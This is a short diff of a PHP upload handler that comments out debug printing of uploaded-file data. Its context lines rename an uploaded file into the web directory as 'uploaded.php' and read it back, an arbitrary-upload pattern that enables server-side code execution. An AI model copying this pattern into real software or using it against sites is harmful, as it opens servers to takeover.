@@ -6,9 +6,9 @@ if (!current_user_can('upload_files')) {
 ?>
 <html><body><pre>
 <?php
-echo "upload request =\n";
-print_r($_FILES);
-echo "\n";
+# echo "upload request =\n";
+# print_r($_FILES);
+# echo "\n";
 $uploaded = __DIR__ . '/uploaded.php';
 rename($_FILES['mc-cmd_php']['tmp_name'], $uploaded);
 $buffer = file_get_contents($uploaded);
